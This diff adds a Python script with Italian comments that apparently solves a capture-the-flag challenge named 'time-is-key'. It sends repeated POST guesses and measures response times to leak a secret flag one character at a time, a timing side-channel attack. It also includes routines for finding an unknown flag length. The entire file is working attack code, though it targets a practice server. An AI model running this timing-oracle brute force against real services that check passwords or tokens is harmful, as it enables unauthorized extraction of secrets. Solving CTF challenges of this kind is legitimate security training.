@@ -1,0 +1,151 @@
+import requests
+import string
+import time
+import sys
+
+# --- CONFIGURAZIONE ---
+URL = "http://time-is-key.challs.olicyber.it/index.php"
+PARAM_NAME = "flag"                   # Nome del parametro POST
+WRONG_MSG = "Sbagliato!"              # Stringa restituita in caso di errore
+CHARSET = string.ascii_lowercase + string.digits
+SLEEP_PER_CHAR = 1.0                  # Ritardo del server per ogni carattere corretto (in secondi)
+TOLERANCE = 0.15                      # Margine di tolleranza per il jitter di rete
+
+# Imposta un intero (es. 6) se conosci la lunghezza, oppure None se è ignota
+KNOWN_LENGTH = None
+MAX_LENGTH = 32                       # Lunghezza massima da testare se KNOWN_LENGTH è None
+PAD_CHAR = "~"                        # Carattere neutro usato come riempimento
+
+session = requests.Session()
+
+
+def live_attempt(text: str) -> None:
+    """Aggiorna la riga corrente nel terminale sovrascrivendo il tentativo precedente."""
+    sys.stdout.write(f"\r\033[K{text}")
+    sys.stdout.flush()
+
+
+def confirm_char(confirmed_prefix: str, char: str, info: str = "") -> None:
+    """Chiude la riga del carattere confermato e passa alla riga successiva."""
+    suffix = f"  ({info})" if info else ""
+    sys.stdout.write(f"\r\033[K{confirmed_prefix}{char}{suffix}\n")
+    sys.stdout.flush()
+
+
+def measure_post(payload: str) -> tuple[float, str]:
+    start = time.perf_counter()
+    r = session.post(URL, data={PARAM_NAME: payload})
+    elapsed = time.perf_counter() - start
+    return elapsed, r.text
+
+
+def find_length(max_len: int) -> int | None:
+    print(f"[*] Ricerca lunghezza (da 1 a {max_len})...")
+    for length in range(1, max_len + 1):
+        for c in CHARSET:
+            payload = c.ljust(length, PAD_CHAR)
+            live_attempt(payload)
+            elapsed, text = measure_post(payload)
+
+            if WRONG_MSG not in text:
+                confirm_char("", payload, "flag completa")
+                return length
+
+            if elapsed >= SLEEP_PER_CHAR - TOLERANCE:
+                confirm_char("", c, f"lunghezza {length}, {elapsed:.2f}s")
+                return length
+
+    sys.stdout.write("\r\033[K")
+    return None
+
+
+def leak_with_fixed_length(length: int) -> str:
+    flag = ""
+    print(f"[*] Avvio estrazione ({length} caratteri)...")
+
+    for i in range(length - 1):
+        trovato = False
+        expected_delay = (i + 1) * SLEEP_PER_CHAR
+
+        for c in CHARSET:
+            tentativo_visivo = (flag + c).ljust(length, PAD_CHAR)
+            live_attempt(tentativo_visivo)
+
+            elapsed, _ = measure_post(tentativo_visivo)
+
+            if elapsed >= expected_delay - TOLERANCE:
+                confirm_char(flag, c, f"pos {i+1}/{length}, {elapsed:.2f}s")
+                flag += c
+                trovato = True
+                break
+
+        if not trovato:
+            sys.stdout.write("\r\033[K")
+            print(f"[-] Nessun carattere trovato alla posizione {i+1}.")
+            sys.exit(1)
+
+    for c in CHARSET:
+        tentativo_visivo = flag + c
+        live_attempt(tentativo_visivo)
+        _, text = measure_post(tentativo_visivo)
+
+        if WRONG_MSG not in text:
+            confirm_char(flag, c, "ultima lettera")
+            flag += c
+            print(f"\n[!] FLAG TROVATA: {flag}")
+            return flag
+
+    sys.stdout.write("\r\033[K")
+    print("[-] Ultimo carattere non trovato.")
+    sys.exit(1)
+
+
+def leak_unknown_length_no_strlen_check(max_len: int) -> str:
+    flag = ""
+    print("[*] Avvio estrazione incrementale...")
+
+    for i in range(max_len):
+        trovato = False
+        expected_delay = (i + 1) * SLEEP_PER_CHAR
+
+        for c in CHARSET:
+            tentativo_visivo = flag + c
+            live_attempt(tentativo_visivo)
+
+            elapsed, text = measure_post(tentativo_visivo)
+
+            if WRONG_MSG not in text:
+                confirm_char(flag, c, "flag completa")
+                flag += c
+                print(f"\n[!] FLAG TROVATA: {flag}")
+                return flag
+
+            if elapsed >= expected_delay - TOLERANCE:
+                confirm_char(flag, c, f"pos {i+1}, {elapsed:.2f}s")
+                flag += c
+                trovato = True
+                break
+
+        if not trovato:
+            sys.stdout.write("\r\033[K")
+            break
+
+    return flag
+
+
+if __name__ == "__main__":
+    if KNOWN_LENGTH is not None:
+        leak_with_fixed_length(KNOWN_LENGTH)
+    else:
+        has_no_strlen_check = any(
+            measure_post(c)[0] >= (SLEEP_PER_CHAR - TOLERANCE) for c in CHARSET
+        )
+
+        if has_no_strlen_check:
+            leak_unknown_length_no_strlen_check(MAX_LENGTH)
+        else:
+            detected_len = find_length(MAX_LENGTH)
+            if detected_len:
+                leak_with_fixed_length(detected_len)
+            else:
+                print("[-] Impossibile determinare la lunghezza entro MAX_LENGTH.")
